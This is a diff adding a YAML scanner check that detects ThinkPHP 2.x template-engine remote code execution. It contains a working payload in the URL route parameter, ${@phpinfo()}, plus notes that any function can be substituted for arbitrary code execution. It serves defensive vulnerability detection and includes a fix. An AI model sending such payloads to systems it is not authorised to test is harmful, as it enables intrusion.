@@ -1,0 +1,67 @@
+Id: null
+VulnIde: vuln-yh-thinkphp-2-template-rce
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+- Method: GET
+  Url: /index.php?s=/index/index/name/${@phpinfo()}
+  Headers: |
+    User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+  Remark: thinkphp 2.x Lite 模板引擎解析缺陷：路由参数 name 中的 ${@func()} 表达式被模板引擎求值，@phpinfo() 无破坏性地证明表达式注入存在（可升级为任意代码执行）
+MatchRules:
+- MatchType: text
+  ResponseIndex: 0
+  Target: body
+  Condition: contains_all
+  Content: |-
+    <title>phpinfo()</title>
+    Configuration File
+  Logic: and
+  Remark: phpinfo() 输出的两个独有特征同时命中（phpinfo 页标题 + php.ini 配置路径表），表达式注入成立
+TestDepth: single-domain
+Verification: verified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-94
+CvssScore: '9.8'
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+Fingerprint: ThinkPHP
+Lang: [php]
+Tech: [thinkphp]
+Tags: [rce, thinkphp, template-injection]
+TagStatus: reviewed
+References: https://github.com/vulhub/vulhub/tree/master/thinkphp/2-rce
+PocType: yaml
+PocNum: 1
+Hash: ''
+Languages:
+  cn:
+    Name: ThinkPHP 2.x Lite 模板引擎远程代码执行漏洞
+    Description: |-
+      ThinkPHP 2.x 早期版本的 Lite 模板引擎会把路由参数中的 ${@function()} 表达式当 PHP 代码
+      求值，攻击者可通过 /index.php?s=/index/index/name/${@任意函数()} 执行任意代码。
+      【判定依据】请求 /index.php?s=/index/index/name/${@phpinfo()} 的响应同时命中 phpinfo 页面
+      两个独有特征（<title>phpinfo()</title> 与 Configuration File），证明模板表达式注入成立，
+      同一注入点可执行任意代码。
+      【已知欠债】站点自定义路由若不透传 name 参数则漏报；phpinfo 被系统禁用（disable_functions）
+      时需换用其他函数（如 var_dump(1) 类特征）人工复测。
+    Solution: 升级 ThinkPHP 至受支持版本（2.x 已停止维护，建议迁移 5.0.24+ / 8.x）；禁止模板引擎对路由参数做表达式求值。
+    AffectedProducts: ThinkPHP 2.x
+  en:
+    Name: ThinkPHP 2.x Lite Template Engine RCE
+    Description: |-
+      Early ThinkPHP 2.x versions evaluate ${@function()} expressions in route parameters through
+      the Lite template engine, allowing arbitrary code execution via
+      /index.php?s=/index/index/name/${@function()}.
+      [Judgment basis] Requesting /index.php?s=/index/index/name/${@phpinfo()} returns a response
+      matching two unique phpinfo signatures simultaneously (<title>phpinfo()</title> and
+      Configuration File), proving template expression injection, which escalates to arbitrary
+      code execution on the same injection point.
+      [Known gap] Misses when custom routes do not pass the name parameter through, or when
+      phpinfo is disabled (disable_functions) — alternate functions need manual retest.
+    Solution: Migrate off the unmaintained 2.x line to a supported ThinkPHP release (5.0.24+ / 8.x); stop evaluating route-parameter expressions in templates.
+    AffectedProducts: ThinkPHP 2.x
+DefaultLanguage: cn
+AddTime: 2026-11-21T21:35:00+08:00
